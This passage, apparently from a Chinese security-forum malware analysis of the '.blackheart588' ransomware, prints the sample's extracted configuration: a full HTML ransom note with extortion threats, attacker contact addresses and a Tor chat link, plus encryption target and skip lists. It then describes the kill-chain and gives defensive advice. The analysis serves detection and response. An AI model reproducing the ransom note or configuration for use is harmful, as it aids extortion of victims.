margin: 40px 0;\n            border-radius: 12px;\n            border: 2px solid #ffc107;\n        }\n        \n        .report-content ul {\n            padding-left: 30px;\n            margin: 20px 0;\n        }\n        \n        .report-content li {\n            margin-bottom: 12px;\n            line-height: 1.7;\n        }\n        \n        /* Footer */\n        .footer {\n            text-align: center;\n            padding: 30px;\n            color: #aaa;\n            font-size: 0.9rem;\n            border-top: 1px solid rgba(255, 255, 255, 0.1);\n            margin-top: 50px;\n        }\n        \n        /* Scroll to top button */\n        .scroll-top {\n            position: fixed;\n            bottom: 30px;\n            right: 30px;\n            background: #dc3546;\n            color: white;\n            width: 60px;\n            height: 60px;\n            border-radius: 50%;\n            display: flex;\n            align-items: center;\n            justify-content: center;\n            cursor: pointer;\n            opacity: 0.8;\n            transition: all 0.3s;\n            z-index: 1000;\n            box-shadow: 0 5px 15px rgba(220, 53, 70, 0.4);\n            font-size: 1.5rem;\n        }\n        \n        .scroll-top:hover {\n            opacity: 1;\n            transform: translateY(-5px);\n        }\n        \n        /* Responsive design */\n        [@media](https://www.t00ls.com/space-uid-666.html) (max-width: 768px) {\n            .container {\n                padding: 15px;\n            }\n            \n            .notification-header h1 {\n                font-size: 1.8rem;\n            }\n            \n            .notification-banner h2 {\n                font-size: 1.5rem;\n            }\n            \n            .highlight {\n                font-size: 1.4rem;\n            }\n            \n            .notification-body, .report-content {\n                padding: 25px;\n            }\n            \n            .report-content h1 {\n                font-size: 1.8rem;\n            }\n            \n            .report-content h2 {\n                font-size: 1.4rem;\n            }\n            \n            .report-divider h2 {\n                font-size: 1.4rem;\n                padding: 12px 30px;\n            }\n            \n            .report-content .key-stats {\n                grid-template-columns: 1fr;\n            }\n            \n            .contact-container {\n                flex-direction: column;\n            }\n            \n            .scroll-top {\n                width: 50px;\n                height: 50px;\n                font-size: 1.2rem;\n            }\n        }\n        \n        [@media](https://www.t00ls.com/space-uid-666.html) (max-width: 480px) {\n            .notification-header h1 {\n                font-size: 1.6rem;\n            }\n            \n            .notification-banner h2 {\n                font-size: 1.3rem;\n            }\n            \n            .identifier {\n                font-size: 1rem;\n                padding: 12px 20px;\n            }\n            \n            .report-content {\n                padding: 20px;\n            }\n            \n            .report-content table {\n                font-size: 0.85rem;\n            }\n            \n            .report-content th, .report-content td {\n                padding: 10px;\n            }\n        }\n    &lt;/style&gt;\n&lt;/head&gt;\n&lt;body&gt;\n    &lt;div class=\"background\"&gt;&lt;/div&gt;\n    \n    &lt;div class=\"container\"&gt;\n        &lt;!-- Ransomware Notification Section --&gt;\n        &lt;div class=\"notification-header\"&gt;\n            &lt;h1&gt;NETWORK SECURITY NOTIFICATION&lt;/h1&gt;\n            &lt;div class=\"identifier\"&gt;YOUR PERSONAL ID: [IDENTIFIER]&lt;/div&gt;\n        &lt;/div&gt;\n        \n        &lt;div class=\"notification-content\"&gt;\n            &lt;div class=\"notification-banner\"&gt;\n                &lt;h2&gt;\n                    YOUR CORPORATE NETWORK HAS BEEN\n                &lt;/h2&gt;\n                &lt;div class=\"highlight\"&gt;COMPROMISED &amp;amp; ENCRYPTED&lt;/div&gt;\n            &lt;/div&gt;\n            \n            &lt;div class=\"notification-body\"&gt;\n                &lt;h3 class=\"text-center\"&gt;\n                    &lt;i class=\"fas fa-lock\"&gt;&lt;/i&gt; Your files are secured with military-grade encryption (RSA-4096 + AES-256)\n                &lt;/h3&gt;\n                \n                &lt;div class=\"warning-box\"&gt;\n                    &lt;b&gt;\n                        &lt;i class=\"fas fa-exclamation-triangle\"&gt;&lt;/i&gt; WARNING: ANY ATTEMPT TO RESTORE FILES WITH THIRD-PARTY SOFTWARE WILL CAUSE PERMANENT DATA CORRUPTION. DO NOT MODIFY OR RENAME ENCRYPTED FILES.\n                    &lt;/b&gt;\n                &lt;/div&gt;\n                \n                &lt;p&gt;\n                    We have successfully infiltrated your network and encrypted critical data. All compromised information including confidential documents, financial records, and personal data is securely stored on our private servers. This server will be permanently destroyed upon confirmation of your payment. Failure to comply will result in public release of all data to media outlets and data brokers.\n                &lt;/p&gt;\n                \n                &lt;p&gt;\n                    We operate purely for financial gain, not to damage your operations. To verify our capability, we offer free decryption of 2&amp;ndash;3 non-critical files as proof of our solution.\n                &lt;/p&gt;\n                \n                &lt;h3 class=\"text-center\"&gt;Contact us immediately for pricing and decryption software&lt;/h3&gt;\n                \n                &lt;div class=\"warning-box\"&gt;\n                    &lt;div class=\"contact-container\"&gt;\n                        &lt;p&gt;&lt;b&gt;&lt;i class=\"fas fa-envelope\"&gt;&lt;/i&gt; EMAIL:&lt;/b&gt;&lt;/p&gt;\n                        &lt;div class=\"contact-info\"&gt;\n                            &lt;p&gt;&lt;a href=\"mailto:<a href="/cdn-cgi/l/email-protection" class="__cf_email__" data-cfemail="304255535f46554249017043515c515d5144591e465940">[email&nbsp;protected]</a>\"&gt;&lt;i class=\"fas fa-at\"&gt;&lt;/i&gt; [email]<a href="/cdn-cgi/l/email-protection" class="__cf_email__" data-cfemail="a8dacdcbc7decddad199e8dbc9c4c9c5c9dcc186dec1d8">[email&nbsp;protected]</a>[/email]&lt;/a&gt;&lt;/p&gt;\n                            &lt;p&gt;&lt;a href=\"mailto:<a href="/cdn-cgi/l/email-protection" class="__cf_email__" data-cfemail="c7b5a2a4a8b1a2b5bef687a6aaa9aebea6b3e9bfbebd">[email&nbsp;protected]</a>\"&gt;&lt;i class=\"fas fa-at\"&gt;&lt;/i&gt; [email]<a href="/cdn-cgi/l/email-protection" class="__cf_email__" data-cfemail="255740464a5340575c146544484b4c5c44510b5d5c5f">[email&nbsp;protected]</a>[/email]&lt;/a&gt;&lt;/p&gt;\n                        &lt;/div&gt;\n                    &lt;/div&gt;\n                    \n                    &lt;p class=\"text-center\"&gt;\n                        &lt;i class=\"fas fa-shield-alt\"&gt;&lt;/i&gt; For secure communication, create a new account at: \n                        &lt;a href=\"https://protonmail.com\" target=\"_blank\"&gt;protonmail.com&lt;/a&gt;\n                    &lt;/p&gt;\n                    \n                    &lt;div class=\"urgent-alert\"&gt;\n                        &lt;i class=\"fas fa-clock\"&gt;&lt;/i&gt; CONTACT US WITHIN 72 HOURS TO PREVENT PRICE INCREASE\n                    &lt;/div&gt;\n                    \n                    &lt;div class=\"contact-info\"&gt;\n                        &lt;p&gt;&lt;i class=\"fas fa-user-secret\"&gt;&lt;/i&gt; TOR CHAT (24/7 SUPPORT):&lt;/p&gt;\n                        &lt;a href=\"http://qd7pcafncosqfqu3ha6fcx4h6sr7tzwagzpcdcnytiw3b6varaeqv5yd.onion\"&gt;\n                            [url]http://qd7pcafncosqfqu3ha6fcx4h6sr7tzwagzpcdcnytiw3b6varaeqv5yd.onion[/url]\n                        &lt;/a&gt;\n                    &lt;/div&gt;\n                    \n                    &lt;div class=\"contact-info\"&gt;\n                        &lt;p&gt;&lt;i class=\"fas fa-comment-dots\"&gt;&lt;/i&gt; qTox ID:&lt;/p&gt;\n                        &lt;div class=\"tox-id\"&gt;7C564920870C0D33535D2012ECDDE389FE25BAF7AF427DD584EE39C04AF8CF024F8BFA93D8DB&lt;/div&gt;\n                    &lt;/div&gt;\n                &lt;/div&gt;\n            &lt;/div&gt;\n        &lt;/div&gt;\n        \n        &lt;!-- Report Section Divider --&gt;\n        &lt;div class=\"report-divider\"&gt;\n            &lt;h2&gt;&lt;i class=\"fas fa-file-contract\"&gt;&lt;/i&gt; DATA BREACH REGULATORY CONSEQUENCES REPORT&lt;/h2&gt;\n        &lt;/div&gt;\n        \n        &lt;!-- Regulatory Consequences Report --&gt;\n        &lt;div class=\"report-content\"&gt;\n            &lt;h1&gt;Global Data Breach Regulatory Liability Analysis&lt;/h1&gt;\n            \n            &lt;div class=\"key-stats\"&gt;\n                &lt;div class=\"stat-card\"&gt;\n                    &lt;span class=\"stat-number\"&gt;&amp;euro;20M&lt;/span&gt;\n                    &lt;div&gt;Maximum EU GDPR Fine&lt;/div&gt;\n                &lt;/div&gt;\n                &lt;div class=\"stat-card\"&gt;\n                    &lt;span class=\"stat-number\"&gt;$4.88M&lt;/span&gt;\n                    &lt;div&gt;Average Breach Cost (2024)&lt;/div&gt;\n                &lt;/div&gt;\n                &lt;div class=\"stat-card\"&gt;\n                    &lt;span class=\"stat-number\"&gt;277&lt;/span&gt;\n                    &lt;div&gt;Days Recovery Time&lt;/div&gt;\n                &lt;/div&gt;\n                &lt;div class=\"stat-card\"&gt;\n                    &lt;span class=\"stat-number\"&gt;65%&lt;/span&gt;\n                    &lt;div&gt;Customer Attrition Rate&lt;/div&gt;\n                &lt;/div&gt;\n            &lt;/div&gt;\n\n            &lt;div class=\"region-section eu-section\"&gt;\n                &lt;h2&gt;European Union Regulations&lt;/h2&gt;\n                \n                &lt;div class=\"highlight\"&gt;\n                    &lt;strong&gt;Primary Regulation:&lt;/strong&gt; General Data Protection Regulation (GDPR) &amp;ndash; Regulation (EU) 2016/679\n                &lt;/div&gt;\n                \n                &lt;h3&gt;Key Requirements&lt;/h3&gt;\n                &lt;ul&gt;\n                    &lt;li&gt;&lt;strong&gt;Articles 33&amp;ndash;34:&lt;/strong&gt; Mandatory 72-hour breach notification to authorities&lt;/li&gt;\n                    &lt;li&gt;&lt;strong&gt;Article 83:&lt;/strong&gt; Fines up to &lt;span class=\"fine-amount\"&gt;&amp;euro;20 million or 4% of global annual revenue&lt;/span&gt; (whichever is higher)&lt;/li&gt;\n                    &lt;li&gt;&lt;strong&gt;Article 82:&lt;/strong&gt; Right to compensation for damages&lt;/li&gt;\n                &lt;/ul&gt;\n                \n                &lt;h3&gt;Notable Enforcement Actions&lt;/h3&gt;\n                &lt;div class=\"case-study\"&gt;\n                    &lt;strong&gt;Meta (Facebook):&lt;/strong&gt; &lt;span class=\"fine-amount\"&gt;&amp;euro;1.2 billion&lt;/span&gt; (2023) &amp;ndash; Data transfers violation&lt;br&gt;\n                    &lt;strong&gt;Amazon:&lt;/strong&gt; &lt;span class=\"fine-amount\"&gt;&amp;euro;746 million&lt;/span&gt; (2021) &amp;ndash; Inadequate consent mechanisms&lt;br&gt;\n                    &lt;strong&gt;British Airways:&lt;/strong&gt; &lt;span class=\"fine-amount\"&gt;&amp;euro;229 million&lt;/span&gt; &amp;ndash; 500,000 customer records compromised\n                &lt;/div&gt;\n                \n                &lt;p&gt;&lt;strong&gt;Average Cost of Breach:&lt;/strong&gt; &lt;span class=\"fine-amount\"&gt;&amp;euro;4.67 million&lt;/span&gt; (IBM Security 2024 Report)&lt;/p&gt;\n            &lt;/div&gt;\n\n            &lt;div class=\"region-section usa-section\"&gt;\n                &lt;h2&gt;United States Regulations&lt;/h2&gt;\n                \n                &lt;h3&gt;Federal Compliance Frameworks&lt;/h3&gt;\n                \n                &lt;h4&gt;Health Insurance Portability and Accountability Act (HIPAA)&lt;/h4&gt;\n                &lt;ul&gt;\n                    &lt;li&gt;&lt;strong&gt;Civil penalties:&lt;/strong&gt; $141 &amp;ndash; &lt;span class=\"fine-amount\"&gt;$2,134,831&lt;/span&gt; per violation&lt;/li&gt;\n                    &lt;li&gt;&lt;strong&gt;Criminal penalties:&lt;/strong&gt; Up to 10 years imprisonment + $250,000 fines&lt;/li&gt;\n                &lt;/ul&gt;\n                \n                &lt;h4&gt;California Consumer Privacy Act (CCPA/CPRA)&lt;/h4&gt;\n                &lt;ul&gt;\n                    &lt;li&gt;&lt;strong&gt;Regulatory fines:&lt;/strong&gt; $2,500&amp;ndash;$7,500 per violation&lt;/li&gt;\n                    &lt;li&gt;&lt;strong&gt;Private actions:&lt;/strong&gt; $100&amp;ndash;$750 per affected California resident&lt;/li&gt;\n                &lt;/ul&gt;\n                \n                &lt;h3&gt;Major Settlements&lt;/h3&gt;\n                &lt;div class=\"case-study\"&gt;\n                    &lt;strong&gt;Equifax:&lt;/strong&gt; &lt;span class=\"fine-amount\"&gt;$575 million&lt;/span&gt; &amp;ndash; 147 million consumers impacted&lt;br&gt;\n                    &lt;strong&gt;Facebook/Meta:&lt;/strong&gt; &lt;span class=\"fine-amount\"&gt;$5 billion&lt;/span&gt; &amp;ndash; FTC privacy violation penalty&lt;br&gt;\n                    &lt;strong&gt;Anthem Inc:&lt;/strong&gt; &lt;span class=\"fine-amount\"&gt;$115 million&lt;/span&gt; &amp;ndash; 79 million medical records breached\n                &lt;/div&gt;\n                \n                &lt;h3&gt;Sector-Specific Impacts&lt;/h3&gt;\n                &lt;ul&gt;\n                    &lt;li&gt;&lt;strong&gt;Healthcare:&lt;/strong&gt; &lt;span class=\"fine-amount\"&gt;$10.93 million&lt;/span&gt; average breach cost&lt;/li&gt;\n                    &lt;li&gt;&lt;strong&gt;Financial Services:&lt;/strong&gt; &lt;span class=\"fine-amount\"&gt;$5.9 million&lt;/span&gt; average breach cost&lt;/li&gt;\n                    &lt;li&gt;&lt;strong&gt;Critical Infrastructure:&lt;/strong&gt; Mandatory reporting within 72 hours (CIRCIA 2022)&lt;/li&gt;\n                &lt;/ul&gt;\n            &lt;/div&gt;\n\n            &lt;div class=\"region-section asia-section\"&gt;\n                &lt;h2&gt;Asia-Pacific Regulations&lt;/h2&gt;\n                \n                &lt;table&gt;\n                    &lt;thead&gt;\n                        &lt;tr&gt;\n                            &lt;th&gt;Jurisdiction&lt;/th&gt;\n                            &lt;th&gt;Governing Law&lt;/th&gt;\n                            &lt;th&gt;Maximum Fine&lt;/th&gt;\n                            &lt;th&gt;Criminal Liability&lt;/th&gt;\n                        &lt;/tr&gt;\n                    &lt;/thead&gt;\n                    &lt;tbody&gt;\n                        &lt;tr&gt;\n                            &lt;td&gt;&lt;strong&gt;South Korea&lt;/strong&gt;&lt;/td&gt;\n                            &lt;td&gt;Personal Information Protection Act (PIPA)&lt;/td&gt;\n                            &lt;td&gt;&lt;span class=\"fine-amount\"&gt;₩30M + 3% revenue&lt;/span&gt;&lt;/td&gt;\n                            &lt;td&gt;6 months imprisonment&lt;/td&gt;\n                        &lt;/tr&gt;\n                        &lt;tr&gt;\n                            &lt;td&gt;&lt;strong&gt;Singapore&lt;/strong&gt;&lt;/td&gt;\n                            &lt;td&gt;Personal Data Protection Act (PDPA)&lt;/td&gt;\n                            &lt;td&gt;&lt;span class=\"fine-amount\"&gt;S$1M or 10% revenue&lt;/span&gt;&lt;/td&gt;\n                            &lt;td&gt;2 years imprisonment&lt;/td&gt;\n                        &lt;/tr&gt;\n                        &lt;tr&gt;\n                            &lt;td&gt;&lt;strong&gt;Japan&lt;/strong&gt;&lt;/td&gt;\n                            &lt;td&gt;Act on Protection of Personal Information (APPI)&lt;/td&gt;\n                            &lt;td&gt;&lt;span class=\"fine-amount\"&gt;¥100 million&lt;/span&gt;&lt;/td&gt;\n                            &lt;td&gt;1 year imprisonment&lt;/td&gt;\n                        &lt;/tr&gt;\n                        &lt;tr&gt;\n                            &lt;td&gt;&lt;strong&gt;Thailand&lt;/strong&gt;&lt;/td&gt;\n                            &lt;td&gt;Personal Data Protection Act (PDPA)&lt;/td&gt;\n                            &lt;td&gt;&lt;span class=\"fine-amount\"&gt;฿7 million&lt;/span&gt;&lt;/td&gt;\n                            &lt;td&gt;Administrative sanctions&lt;/td&gt;\n                        &lt;/tr&gt;\n                    &lt;/tbody&gt;\n                &lt;/table&gt;\n                \n                &lt;h3&gt;Notable Cases&lt;/h3&gt;\n                &lt;div class=\"case-study\"&gt;\n                    &lt;strong&gt;SK Telecom (South Korea):&lt;/strong&gt; &lt;span class=\"fine-amount\"&gt;₩643 billion market cap loss&lt;/span&gt; &amp;ndash; 26.96 million records&lt;br&gt;\n                    &lt;strong&gt;Singapore IHiS:&lt;/strong&gt; &lt;span class=\"fine-amount\"&gt;S$750,000 fine&lt;/span&gt; &amp;ndash; 1.5 million patient records&lt;br&gt;\n                    &lt;strong&gt;Thai Company:&lt;/strong&gt; &lt;span class=\"fine-amount\"&gt;฿7 million&lt;/span&gt; &amp;ndash; First PDPA violation fine\n                &lt;/div&gt;\n            &lt;/div&gt;\n\n            &lt;div class=\"summary-section\"&gt;\n                &lt;h2&gt;Global Regulatory Penalty Comparison&lt;/h2&gt;\n                \n                &lt;table&gt;\n                    &lt;thead&gt;\n                        &lt;tr&gt;\n                            &lt;th&gt;Region/Jurisdiction&lt;/th&gt;\n                            &lt;th&gt;Maximum Financial Penalty&lt;/th&gt;\n                            &lt;th&gt;Criminal Liability&lt;/th&gt;\n                        &lt;/tr&gt;\n                    &lt;/thead&gt;\n                    &lt;tbody&gt;\n                        &lt;tr&gt;\n                            &lt;td&gt;&lt;strong&gt;European Union (GDPR)&lt;/strong&gt;&lt;/td&gt;\n                            &lt;td&gt;&lt;span class=\"fine-amount\"&gt;&amp;euro;20M or 4% global revenue&lt;/span&gt;&lt;/td&gt;\n                            &lt;td&gt;Member state determination&lt;/td&gt;\n                        &lt;/tr&gt;\n                        &lt;tr&gt;\n                            &lt;td&gt;&lt;strong&gt;USA Federal (HIPAA)&lt;/strong&gt;&lt;/td&gt;\n                            &lt;td&gt;&lt;span class=\"fine-amount\"&gt;$2.13M per violation&lt;/span&gt;&lt;/td&gt;\n                            &lt;td&gt;10 years imprisonment&lt;/td&gt;\n                        &lt;/tr&gt;\n                        &lt;tr&gt;\n                            &lt;td&gt;&lt;strong&gt;California (CCPA)&lt;/strong&gt;&lt;/td&gt;\n                            &lt;td&gt;&lt;span class=\"fine-amount\"&gt;$7,500 per violation&lt;/span&gt;&lt;/td&gt;\n                            &lt;td&gt;Not applicable&lt;/td&gt;\n                        &lt;/tr&gt;\n                        &lt;tr&gt;\n                            &lt;td&gt;&lt;strong&gt;South Korea (PIPA)&lt;/strong&gt;&lt;/td&gt;\n                            &lt;td&gt;&lt;span class=\"fine-amount\"&gt;₩30M + 3% revenue&lt;/span&gt;&lt;/td&gt;\n                            &lt;td&gt;6 months imprisonment&lt;/td&gt;\n                        &lt;/tr&gt;\n                        &lt;tr&gt;\n                            &lt;td&gt;&lt;strong&gt;Singapore (PDPA)&lt;/strong&gt;&lt;/td&gt;\n                            &lt;td&gt;&lt;span class=\"fine-amount\"&gt;S$1M or 10% revenue&lt;/span&gt;&lt;/td&gt;\n                            &lt;td&gt;2 years imprisonment&lt;/td&gt;\n                        &lt;/tr&gt;\n                    &lt;/tbody&gt;\n                &lt;/table&gt;\n            &lt;/div&gt;\n\n            &lt;div class=\"region-section\"&gt;\n                &lt;h2&gt;Business Impact Analysis&lt;/h2&gt;\n                \n                &lt;ul&gt;\n                    &lt;li&gt;&lt;strong&gt;Financial:&lt;/strong&gt; Average breach cost increased to &lt;span class=\"fine-amount\"&gt;$4.88 million&lt;/span&gt; in 2024 (12% YoY growth)&lt;/li&gt;\n                    &lt;li&gt;&lt;strong&gt;Reputational:&lt;/strong&gt; &lt;span class=\"fine-amount\"&gt;65% of consumers&lt;/span&gt; discontinue relationships with breached organizations&lt;/li&gt;\n                    &lt;li&gt;&lt;strong&gt;Operational:&lt;/strong&gt; Mean business disruption period of &lt;span class=\"fine-amount\"&gt;277 days&lt;/span&gt;&lt;/li&gt;\n                    &lt;li&gt;&lt;strong&gt;Regulatory:&lt;/strong&gt; 157% increase in global data protection regulations since 2018&lt;/li&gt;\n                &lt;/ul&gt;\n                \n                &lt;h3&gt;Business Continuity Risks&lt;/h3&gt;\n                &lt;div class=\"case-study\"&gt;\n                    &lt;strong&gt;National Public Data:&lt;/strong&gt; Bankruptcy following breach of 2.7 billion records&lt;br&gt;\n                    &lt;strong&gt;23andMe:&lt;/strong&gt; Bankruptcy proceedings after 6.9 million genetic profiles exposed&lt;br&gt;\n                    &lt;strong&gt;Retail Chain:&lt;/strong&gt; 42% revenue decline post-breach (Forrester Research)\n                &lt;/div&gt;\n                \n                &lt;div class=\"highlight\"&gt;\n                    &lt;strong&gt;Conclusion:&lt;/strong&gt; Data breaches represent existential threats to organizational viability through regulatory penalties, litigation exposure, customer attrition, and operational disruption. Proactive resolution minimizes financial and reputational damage.\n                &lt;/div&gt;\n            &lt;/div&gt;\n\n            &lt;div class=\"references\"&gt;\n                &lt;h3&gt;Reference Documentation&lt;/h3&gt;\n                &lt;p&gt;&lt;em&gt;This analysis incorporates statutory requirements, enforcement actions, and cost data from: EU GDPR (2016/679), US HIPAA, CCPA/CPRA, PDPA (Singapore), APPI (Japan), PIPA (South Korea), IBM Security Cost of Data Breach Report (2024), Forrester Research, Gartner, and regulatory enforcement databases.&lt;/em&gt;&lt;/p&gt;\n            &lt;/div&gt;\n        &lt;/div&gt;\n    &lt;/div&gt;\n    \n    &lt;!-- Footer --&gt;\n    &lt;div class=\"footer\"&gt;\n        &lt;p&gt;This communication is confidential and intended solely for the recipient. Unauthorized use prohibited.&lt;/p&gt;\n        &lt;p&gt;&amp;copy; 2024 Network Security Operations&lt;/p&gt;\n    &lt;/div&gt;\n    \n    &lt;!-- Scroll to top button --&gt;\n    &lt;div class=\"scroll-top\" onclick=\"window.scrollTo({top: 0, behavior: 'smooth'})\"&gt;\n        &lt;i class=\"fas fa-arrow-up\"&gt;&lt;/i&gt;\n    &lt;/div&gt;\n    \n    &lt;script&gt;\n        // Show/hide scroll to top button\n        window.addEventListener('scroll', function() {\n            const scrollButton = document.querySelector('.scroll-top');\n            if (window.scrollY &gt; 500) {\n                scrollButton.style.display = 'flex';\n            } else {\n                scrollButton.style.display = 'none';\n            }\n        });\n        \n        // Add subtle animation to stats\n        document.addEventListener('DOMContentLoaded', function() {\n            const statCards = document.querySelectorAll('.stat-card');\n            statCards.forEach((card, index) =&gt; {\n                setTimeout(() =&gt; {\n                    card.style.opacity = '1';\n                    card.style.transform = 'translateY(0)';\n                }, 300 * index);\n            });\n        });\n    &lt;/script&gt;\n&lt;/body&gt;\n&lt;/html&gt;",
+"requirementsFileName": "read_to_decrypt_files.html",
+"skipExtensions": [
+".dll",
+".sys",
+".readtext*",
+".readtext95"
+],
+"skipPathes": [
+"C:\\perflogs",
+"C:\\Intel",
+"C:\\HP",
+"C:\\AMD",
+"C:\\Dell",
+"C:\\Drivers",
+"C:\\inetpub",
+"B:\\Boot",
+"A:\\Boot",
+"B:\\EFI",
+"A:\\EFI",
+"C:\\ProgramData\\Anydesk",
+":\\Boot"
+],
+"startPathes": [
+"/volume/",
+"/vmfs/",
+"/share/",
+"/volumeusb/",
+"/volume0/",
+"/volume1",
+"/volume2",
+"/volumeUSB1",
+"/volume3",
+"/volume4",
+"/volume5",
+"/volume6",
+"/shares"
+],
+"threadPool": true,
+"threadPoolMaxThreads": 32,
+"threadPoolPriorityExtensions": [
+".sql",
+".bak",
+".VHDX"
+]
+}</code></pre>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2511/251118154981e0f03cdb886d25.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2511/251118154981e0f03cdb886d25.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>Block模式是该勒索软件的一种智能队列管理和动态负载均衡机制，用于优化多线程加密性能并提供实时监控能力。通过智能队列管理系统将发现的文件先加入待处理队列，然后由动态调整的工作线程池批量处理，同时实时监控CPU使用率——当CPU占用超过90%时自动减少线程数避免系统卡顿，CPU空闲时则增加并发度提升加密速度</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2511/2511181548c1c35c3ac1aab4dc.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2511/2511181548c1c35c3ac1aab4dc.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>直接加密模式为直接对文件进行加密</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2511/2511181549245e4b09af400c78.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2511/2511181549245e4b09af400c78.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h4>4.1.8 encrypt_single_file函数</h4>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2511/25111815494191558241bfa97d.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2511/25111815494191558241bfa97d.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2511/251118155193623bf5d444dce6.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2511/251118155193623bf5d444dce6.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2511/2511181551c86bf7516dd698ec.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2511/2511181551c86bf7516dd698ec.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h4>4.1.9 chacha20_encrypt_file_content</h4>
+<p>加密文件的核心函数，条状加密。</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2511/251118155216ec4a40d17ffc0d.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2511/251118155216ec4a40d17ffc0d.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h4>4.10 sub_14003CA40</h4>
+<p>rsa密钥对初始化</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2511/25111815531a89f808c2bad635.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2511/25111815531a89f808c2bad635.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h2>5.病毒分析概览</h2>
+<p>该样本属于具备典型勒索软件全链路特征的加密型威胁：感染后首先通过内置的 preRunCommands 杀死/停止数据库与备份相关进程并删除卷影副本（vssadmin/wbadmin/wmic 等）以阻断恢复路径，清空回收站并尝试修改引导恢复策略以增加破坏性；持久化通过添加启动项实现（add_to_startup）；文件加密采用条状加密策略（每条 1136023 字节，累计加密上限 3853566 字节），对非黑名单后缀文件进行加密并在原名后追加扩展名 .blackheart588，加密内容使用 ChaCha20（本地随机 KEY 生成流程）配合内置 RSA 公钥进行密钥保护；加密器以多线程/线程池（最多 32 线程，含 Block 模式的智能队列与动态负载均衡）遍历挂载盘并按排除路径跳过系统目录与特定厂商目录，运行时可显示加密进度窗口且支持更换桌面壁纸（可选）；配置中包含固定 masterPublicKey、跳过路径/后缀列表、优先加密的扩展名与线程优先级规则，说明样本针对大型企业环境做了优化（优先停止 SQL/备份服务、并发加速、CPU 占用自调节）。总体来看，该勒索样本在传播与破坏链路上以“阻断恢复 → 快速并发加密 → 密钥外包（RSA 保护）”为核心，易于通过监测异常 preRunCommands 调用、卷影删除、批量 taskkill/wbadmin 活动及大量 .blackheart588 新增文件名进行检测和响应。</p>
+<h2>6.安全建议</h2>
+<p>针对该勒索软件的安全建议：</p>
+<h3>1. 终端防护强化</h3>
+<ul>
+<li>部署EDR解决方案</li>
+<li>设置进程创建监控策略</li>
+<li>更新反病毒软件特征库</li>
+</ul>
+<h3>2. 网络层防御措施</h3>
+<ul>
+<li>启用DNS流量监控，设置针对异常域名解析的告警阈值</li>
+<li>部署网络流量解密设备，对SSL/TLS通信进行深度检测</li>
+</ul>
+<h3>3. 应急响应建议</h3>
+<ul>
+<li>立即进行全网威胁狩猎</li>
+<li>对最近72小时内存在异常进程创建记录的主机进行取证分析</li>
+<li>建立服务白名单机制，对未签名的系统服务创建行为实施阻断</li>
+</ul></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Reverse-articles.html">逆向破解</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/01/52/04_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-15204.html"><span>sierting</span></a><span class="posts">2篇文章</span><span class="posts">25篇回复</span><span class="verify"><img src="/images/certification.png" alt="思而听网络科技有限公司" title="思而听网络科技有限公司"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
